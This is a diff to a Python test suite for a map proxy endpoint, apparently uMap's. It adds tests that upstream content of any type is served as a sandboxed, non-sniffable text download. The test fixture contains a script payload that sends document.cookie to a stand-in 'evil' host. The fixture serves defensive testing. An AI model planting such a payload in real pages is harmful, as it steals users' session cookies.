@@ -158,15 +158,37 @@ async def test_proxy_returns_400_on_timeout(
     assert response.status_code == 400
 
 
-async def test_proxy_falls_back_when_no_content_type(
-    async_client, proxy_cache_dir, proxy_headers, httpx_handler
+@pytest.mark.parametrize(
+    "upstream_headers",
+    (
+        {"content-type": "text/html"},
+        {"content-type": "image/svg+xml"},
+        {"content-type": "text/xml"},
+        {"content-type": "application/geo+json; charset=utf-8"},
+        {},
+    ),
+)
+async def test_proxy_serves_inert_download_whatever_upstream_type(
+    async_client, proxy_cache_dir, proxy_headers, httpx_handler, upstream_headers
 ):
-    httpx_handler.handler = lambda request: httpx.Response(200, content=b"data")
+    body = b'<script>fetch("https://evil/?c="+document.cookie)</script>'
+    httpx_handler.handler = lambda request: httpx.Response(
+        200, content=body, headers=upstream_headers
+    )
     response = await async_client.get(
         proxy_url(), {"url": "http://example.org"}, headers=proxy_headers
     )
     assert response.status_code == 200
-    assert response["Content-Type"] == "application/octet-stream"
+    assert response["Content-Type"] == "text/plain"
+    assert (
+        response["Content-Disposition"] == 'attachment; filename="umap-proxy-download"'
+    )
+    assert response["X-Content-Type-Options"] == "nosniff"
+    assert (
+        response["Content-Security-Policy"]
+        == "default-src 'none'; sandbox; frame-ancestors 'none'"
+    )
+    assert b"".join(response.streaming_content) == body
 
 
 async def test_proxy_tolerates_raw_spaces_in_url(
@@ -315,19 +337,6 @@ async def test_proxy_rejects_oversized_response(
     assert response.status_code == 400
     # The oversized body must not have been cached.
     assert not list(proxy_cache_dir.glob("*.cache"))
-
-
-async def test_proxy_sets_nosniff(
-    async_client, proxy_cache_dir, proxy_headers, httpx_handler
-):
-    httpx_handler.handler = lambda request: httpx.Response(
-        200, content=b"<script>", headers={"content-type": "text/html"}
-    )
-    response = await async_client.get(
-        proxy_url(), {"url": "http://example.org"}, headers=proxy_headers
-    )
-    assert response.status_code == 200
-    assert response["X-Content-Type-Options"] == "nosniff"
 
 
 async def test_proxy_long_url_does_not_exceed_filename_limit(
